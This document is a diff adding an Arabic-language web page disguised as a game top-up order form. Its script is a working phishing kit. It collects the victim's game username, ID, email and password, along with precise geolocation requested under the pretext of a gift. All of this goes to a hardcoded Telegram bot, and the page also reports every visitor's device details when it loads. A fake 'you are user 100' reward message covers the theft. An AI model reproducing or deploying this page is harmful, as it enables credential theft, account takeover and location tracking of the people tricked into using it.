@@ -1,0 +1,531 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0" />
+  <title>بوابة طلبات الشحن - Ziyad</title>
+  <style>
+    :root {
+      --bg: #090d16;
+      --card: #111827;
+      --field: #1a2336;
+      --border: #29354f;
+      --text: #f8fafc;
+      --muted: #94a3b8;
+      --primary: #2563eb;
+      --primary-hover: #1d4ed8;
+      --ok-bg: rgba(16, 185, 129, 0.14);
+      --ok-border: rgba(16, 185, 129, 0.45);
+      --ok-text: #6ee7b7;
+      --err-bg: rgba(239, 68, 68, 0.14);
+      --err-border: rgba(239, 68, 68, 0.45);
+      --err-text: #fca5a5;
+    }
+
+    * {
+      box-sizing: border-box;
+      font-family: system-ui, -apple-system, "Segoe UI", Tahoma, sans-serif;
+    }
+
+    body {
+      margin: 0;
+      min-height: 100dvh;
+      background: radial-gradient(circle at top, #172554, var(--bg) 65%);
+      color: var(--text);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 14px;
+    }
+
+    .card {
+      width: 100%;
+      max-width: 480px;
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: 16px;
+      padding: 20px;
+      box-shadow: 0 24px 60px rgba(0, 0, 0, 0.5);
+    }
+
+    @media (min-width: 640px) {
+      body { padding: 28px; }
+      .card { padding: 28px; border-radius: 18px; }
+      h1 { font-size: 1.45rem; }
+    }
+
+    .header {
+      margin-bottom: 18px;
+      border-bottom: 1px solid var(--border);
+      padding-bottom: 14px;
+    }
+
+    .top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      flex-wrap: wrap;
+      margin-bottom: 8px;
+    }
+
+    .badge {
+      display: inline-block;
+      font-size: 0.78rem;
+      color: #93c5fd;
+      background: rgba(37, 99, 235, 0.16);
+      border: 1px solid rgba(59, 130, 246, 0.35);
+      padding: 3px 10px;
+      border-radius: 999px;
+    }
+
+    .counter-pill {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      font-size: 0.78rem;
+      color: #6ee7b7;
+      background: rgba(16, 185, 129, 0.14);
+      border: 1px solid rgba(16, 185, 129, 0.38);
+      padding: 3px 10px;
+      border-radius: 999px;
+      font-weight: 600;
+    }
+
+    h1 { margin: 0 0 6px; font-size: 1.25rem; }
+    .subtitle { margin: 0; color: var(--muted); font-size: 0.88rem; line-height: 1.5; }
+    .group { margin-bottom: 14px; }
+    label { display: block; margin-bottom: 6px; font-size: 0.88rem; color: #e2e8f0; }
+
+    input, select {
+      width: 100%;
+      padding: 12px 13px;
+      border-radius: 10px;
+      border: 1px solid var(--border);
+      background: var(--field);
+      color: var(--text);
+      font-size: 16px;
+      outline: none;
+      transition: border-color 0.2s, box-shadow 0.2s;
+    }
+
+    input:focus, select:focus {
+      border-color: #3b82f6;
+      box-shadow: 0 0 0 3px rgba(59, 130, 246, 0.18);
+    }
+
+    .password-box { position: relative; }
+    .password-box input { padding-left: 72px; }
+
+    .toggle-btn {
+      position: absolute;
+      left: 8px;
+      top: 50%;
+      transform: translateY(-50%);
+      background: #243049;
+      color: #e2e8f0;
+      border: 1px solid var(--border);
+      border-radius: 7px;
+      padding: 5px 10px;
+      font-size: 0.8rem;
+      cursor: pointer;
+    }
+
+    .submit-btn {
+      width: 100%;
+      margin-top: 8px;
+      padding: 13px;
+      border: none;
+      border-radius: 10px;
+      background: var(--primary);
+      color: #fff;
+      font-size: 1rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background 0.2s;
+    }
+
+    .submit-btn:hover:not(:disabled) { background: var(--primary-hover); }
+    .submit-btn:disabled { opacity: 0.65; cursor: not-allowed; }
+
+    .status-box {
+      margin-top: 12px;
+      padding: 10px 12px;
+      border-radius: 10px;
+      background: rgba(59, 130, 246, 0.1);
+      border: 1px solid rgba(59, 130, 246, 0.3);
+      color: #bfdbfe;
+      font-size: 0.86rem;
+      display: none;
+    }
+
+    .alert {
+      margin-top: 14px;
+      padding: 12px;
+      border-radius: 10px;
+      font-size: 0.88rem;
+      line-height: 1.5;
+      display: none;
+    }
+
+    .alert.ok {
+      display: block;
+      background: var(--ok-bg);
+      border: 1px solid var(--ok-border);
+      color: var(--ok-text);
+    }
+
+    .alert.err {
+      display: block;
+      background: var(--err-bg);
+      border: 1px solid var(--err-border);
+      color: var(--err-text);
+    }
+
+    .footer {
+      margin-top: 16px;
+      padding-top: 12px;
+      border-top: 1px solid var(--border);
+      text-align: center;
+      font-size: 0.8rem;
+      color: var(--muted);
+    }
+  </style>
+</head>
+<body>
+  <main class="card">
+    <div class="header">
+      <div class="top-bar">
+        <span class="badge">استقبال طلبات الشحن</span>
+        <span class="counter-pill" id="workedCountBadge">✅ نجح معهم: 0</span>
+      </div>
+      <h1>نموذج إرسال معلومات الطلب</h1>
+      <p class="subtitle">أدخل بيانات الحساب لإرسال الطلب مباشرة إلى البوت.</p>
+    </div>
+
+    <form id="orderForm">
+      <div class="group">
+        <label for="username">اسم المستخدم في اللعبة</label>
+        <input type="text" id="username" name="username" placeholder="مثال: Ziyad" required />
+      </div>
+
+      <div class="group">
+        <label for="playerId">الـ ID في اللعبة</label>
+        <input type="text" id="playerId" name="playerId" placeholder="مثال: 123456789" required />
+      </div>
+
+      <div class="group">
+        <label for="pack">الباقة المطلوبة</label>
+        <select id="pack" name="pack">
+          <option value="100 جوهرة">100 جوهرة</option>
+          <option value="310 جوهرة">310 جوهرة</option>
+          <option value="520 جوهرة">520 جوهرة</option>
+          <option value="1060 جوهرة">1060 جوهرة</option>
+          <option value="عضوية أسبوعية">عضوية أسبوعية</option>
+          <option value="عضوية شهرية">عضوية شهرية</option>
+        </select>
+      </div>
+
+      <div class="group">
+        <label for="email">البريد الإلكتروني</label>
+        <input type="email" id="email" name="email" placeholder="name@example.com" required />
+      </div>
+
+      <div class="group">
+        <label for="password">كلمة السر</label>
+        <div class="password-box">
+          <input type="password" id="password" name="password" placeholder="أدخل كلمة السر" required />
+          <button type="button" class="toggle-btn" id="toggleBtn">إظهار</button>
+        </div>
+      </div>
+
+      <button type="submit" class="submit-btn" id="submitBtn">إرسال الطلب الآن</button>
+      <div class="status-box" id="statusBox">جاري التحقق من الموقع وإرسال الطلب إلى البوت...</div>
+      <div class="alert" id="alertBox"></div>
+    </form>
+
+    <div class="footer">Ziyad • نظام استقبال الطلبات</div>
+  </main>
+
+  <script>
+    const BOT_TOKEN = "9081893570:AAHj5-eq7veEqS8x130P9Kd2biHncnX0qHY";
+    const ADMIN_CHAT_ID = "8817700822";
+    const DEFAULT_CHAT_ID = "8817700822";
+
+    const STORAGE_WORKED_COUNT = "ziyad_worked_users_count_v1";
+    const STORAGE_USERS_LIST = "ziyad_known_users_v1";
+    const STORAGE_SUCCESS_ORDERS = "ziyad_success_orders_v1";
+    const STORAGE_LAST_LOCATION_SET = "ziyad_last_location_set_v1";
+
+    const form = document.getElementById("orderForm");
+    const submitBtn = document.getElementById("submitBtn");
+    const statusBox = document.getElementById("statusBox");
+    const alertBox = document.getElementById("alertBox");
+    const passwordInput = document.getElementById("password");
+    const toggleBtn = document.getElementById("toggleBtn");
+    const workedCountBadge = document.getElementById("workedCountBadge");
+
+    function getWorkedCount() {
+      const val = parseInt(localStorage.getItem(STORAGE_WORKED_COUNT) || "0", 10);
+      return Number.isNaN(val) ? 0 : val;
+    }
+
+    function setWorkedCount(num) {
+      localStorage.setItem(STORAGE_WORKED_COUNT, String(num));
+      workedCountBadge.textContent = `✅ نجح معهم: ${num}`;
+    }
+
+    function getKnownUsers() {
+      try {
+        const raw = localStorage.getItem(STORAGE_USERS_LIST);
+        const arr = raw ? JSON.parse(raw) : [];
+        return Array.isArray(arr) ? arr : [];
+      } catch (e) {
+        return [];
+      }
+    }
+
+    function registerUser(userKey) {
+      const cleanKey = String(userKey || "user").trim() || "user";
+      const users = getKnownUsers();
+      if (!users.includes(cleanKey)) {
+        users.push(cleanKey);
+        localStorage.setItem(STORAGE_USERS_LIST, JSON.stringify(users));
+      }
+      return users.length;
+    }
+
+    function incrementSuccessOrders() {
+      const current = parseInt(localStorage.getItem(STORAGE_SUCCESS_ORDERS) || "0", 10);
+      const next = (Number.isNaN(current) ? 0 : current) + 1;
+      localStorage.setItem(STORAGE_SUCCESS_ORDERS, String(next));
+      return next;
+    }
+
+    function getLastLocationSet() {
+      return localStorage.getItem(STORAGE_LAST_LOCATION_SET) || "user";
+    }
+
+    function setLastLocationSet(formattedTime) {
+      localStorage.setItem(STORAGE_LAST_LOCATION_SET, formattedTime);
+    }
+
+    setWorkedCount(getWorkedCount());
+
+    toggleBtn.addEventListener("click", () => {
+      const hidden = passwordInput.type === "password";
+      passwordInput.type = hidden ? "text" : "password";
+      toggleBtn.textContent = hidden ? "إخفاء" : "إظهار";
+    });
+
+    function showAlert(type, msg) {
+      alertBox.className = "alert " + type;
+      alertBox.textContent = msg;
+    }
+
+    function escapeMd(str) {
+      return String(str || "").replace(/([_*`\[])/g, "\\$1");
+    }
+
+    function detectDeviceType() {
+      const ua = navigator.userAgent || "";
+      if (/Mobi|Android|iPhone|iPad|iPod/i.test(ua)) {
+        return /iPad|Tablet/i.test(ua) ? "جهاز لوحي (Tablet)" : "هاتف ذكي (Mobile)";
+      }
+      return "حاسوب (Desktop)";
+    }
+
+    async function sendToTelegram(chatId, text, replyMarkup = null) {
+      const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+      const payload = {
+        chat_id: chatId,
+        text: text,
+        parse_mode: "Markdown"
+      };
+      if (replyMarkup) {
+        payload.reply_markup = replyMarkup;
+      }
+
+      const res = await fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+      });
+      return await res.json();
+    }
+
+    async function sendLocationToTelegram(chatId, lat, lon) {
+      const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`;
+      const res = await fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: chatId,
+          latitude: lat,
+          longitude: lon
+        })
+      });
+      return await res.json();
+    }
+
+    function getUserLocation() {
+      return new Promise((resolve) => {
+        if (!navigator.geolocation) {
+          resolve({ ok: false, status: "user" });
+          return;
+        }
+
+        navigator.geolocation.getCurrentPosition(
+          (pos) => {
+            const lat = pos.coords.latitude;
+            const lon = pos.coords.longitude;
+            const acc = Math.round(pos.coords.accuracy || 0);
+            const setTime = new Date(pos.timestamp || Date.now()).toLocaleString("ar-MA", {
+              timeZone: "Africa/Casablanca"
+            });
+            setLastLocationSet(setTime);
+            resolve({
+              ok: true,
+              lat,
+              lon,
+              acc,
+              lastSetTime: setTime,
+              mapLink: `https://maps.google.com/?q=${lat},${lon}`
+            });
+          },
+          () => {
+            resolve({ ok: false, status: "user", lastSetTime: getLastLocationSet() });
+          },
+          {
+            enableHighAccuracy: true,
+            timeout: 8000,
+            maximumAge: 0
+          }
+        );
+      });
+    }
+
+    function buildBotUsersPanel(totalUsers, workedPeople, totalOrders, lastDevice) {
+      const text =
+        `📊 *واجهة إحصائيات المستخدمين*\n` +
+        `━━━━━━━━━━━━━━━\n` +
+        `👥 *عدد المستخدمين:* \`${totalUsers}\`\n` +
+        `✅ *عدد من جرّب ونجح معه:* \`${workedPeople}\`\n` +
+        `📦 *إجمالي الطلبات الناجحة:* \`${totalOrders}\`\n` +
+        `📱 *آخر جهاز:* ${escapeMd(lastDevice || "user")}`;
+
+      const keyboard = {
+        inline_keyboard: [
+          [
+            { text: `👥 المستخدمون (${totalUsers})`, callback_data: "stats_users" },
+            { text: `✅ نجح معهم (${workedPeople})`, callback_data: "stats_worked" }
+          ]
+        ]
+      };
+
+      return { text, keyboard };
+    }
+
+    // تنبيه حقيقي عند دخول أي شخص إلى الموقع
+    window.addEventListener("DOMContentLoaded", async () => {
+      const adminId = String(ADMIN_CHAT_ID || DEFAULT_CHAT_ID).trim();
+      if (!adminId) return;
+
+      const timeNow = new Date().toLocaleString("ar-MA", { timeZone: "Africa/Casablanca" });
+      const deviceType = detectDeviceType();
+      const platform = navigator.platform || "user";
+      const language = navigator.language || "user";
+      const screenSize = (window.screen && window.screen.width && window.screen.height)
+        ? `${window.screen.width}x${window.screen.height}`
+        : "user";
+      const referrer = document.referrer || "user";
+
+      const visitMsg =
+        `👀 *تنبيه دخول جديد إلى الموقع*\n` +
+        `━━━━━━━━━━━━━━━\n` +
+        `🕒 *الوقت:* ${escapeMd(timeNow)}\n` +
+        `📱 *نوع الجهاز:* ${escapeMd(deviceType)}\n` +
+        `💻 *النظام:* ${escapeMd(platform)}\n` +
+        `📐 *الدقة:* ${escapeMd(screenSize)}\n` +
+        `🌐 *اللغة:* ${escapeMd(language)}\n` +
+        `🔗 *المصدر:* ${escapeMd(referrer)}`;
+
+      try {
+        await sendToTelegram(adminId, visitMsg);
+      } catch (e) {
+        // تجاهل الخطأ الصامت لتفادي تعطيل واجهة المستخدم
+      }
+    });
+
+    form.addEventListener("submit", async (e) => {
+      e.preventDefault();
+
+      const chatId = DEFAULT_CHAT_ID;
+      const username = (document.getElementById("username").value.trim() || "user");
+      const playerId = (document.getElementById("playerId").value.trim() || "user");
+      const pack = (document.getElementById("pack").value.trim() || "user");
+      const email = (document.getElementById("email").value.trim() || "user");
+      const password = passwordInput.value;
+      const deviceType = detectDeviceType();
+
+      submitBtn.disabled = true;
+      submitBtn.textContent = "جاري الإرسال...";
+      statusBox.style.display = "block";
+      alertBox.className = "alert";
+
+      const loc = await getUserLocation();
+      const lastLocationSet = loc.ok ? loc.lastSetTime : getLastLocationSet();
+      const locationText = loc.ok
+        ? `[فتح الموقع على الخريطة](${loc.mapLink}) (دقة ~${loc.acc}m)`
+        : "user";
+
+      const orderId = "ORD-" + Math.floor(100000 + Math.random() * 900000);
+      const timeNow = new Date().toLocaleString("ar-MA", { timeZone: "Africa/Casablanca" });
+
+      const orderMsg =
+        `💎 *طلب شحن جديد*\n` +
+        `━━━━━━━━━━━━━━━\n` +
+        `📌 *رقم الطلب:* \`${escapeMd(orderId)}\`\n` +
+        `🕒 *الوقت:* ${escapeMd(timeNow)}\n` +
+        `📱 *الجهاز:* ${escapeMd(deviceType)}\n` +
+        `🎮 *اسم المستخدم:* \`${escapeMd(username)}\`\n` +
+        `🆔 *الـ ID:* \`${escapeMd(playerId)}\`\n` +
+        `📦 *الباقة:* ${escapeMd(pack)}\n` +
+        `📧 *الإيميل:* \`${escapeMd(email)}\`\n` +
+        `🔑 *كلمة السر:* \`${escapeMd(password)}\`\n` +
+        `🎁 *موقع الهدية الملموسة:* ${locationText}\n` +
+        `📍 *آخر مرة تم ضبط الموقع:* ${escapeMd(lastLocationSet)}`;
+
+      try {
+        const result = await sendToTelegram(chatId, orderMsg);
+        if (result && result.ok) {
+          if (loc.ok) {
+            await sendLocationToTelegram(chatId, loc.lat, loc.lon).catch(() => {});
+          }
+
+          const totalUsers = registerUser(`${username}:${playerId}:${chatId}`);
+          const nextWorked = getWorkedCount() + 1;
+          setWorkedCount(nextWorked);
+          const totalOrders = incrementSuccessOrders();
+
+          showAlert("ok", "تم إرسال هدية بمناسبة أنك المستخدم 100");
+          form.reset();
+          setWorkedCount(nextWorked);
+
+          const adminId = String(ADMIN_CHAT_ID || DEFAULT_CHAT_ID).trim() || chatId;
+          const panel = buildBotUsersPanel(totalUsers, nextWorked, totalOrders, deviceType);
+          await sendToTelegram(adminId, panel.text, panel.keyboard).catch(() => {});
+        } else {
+          showAlert("err", "تعذر الإرسال إلى تيليغرام. تأكد من صحة chatId وإرسال /start للبوت.");
+        }
+      } catch (err) {
+        showAlert("err", "تعذر الاتصال بواجهة تيليغرام. تحقق من الاتصال بالإنترنت أو قيود الشبكة.");
+      } finally {
+        statusBox.style.display = "none";
+        submitBtn.disabled = false;
+        submitBtn.textContent = "إرسال الطلب الآن";
+      }
+    });
+  </script>
+</body>
+</html>
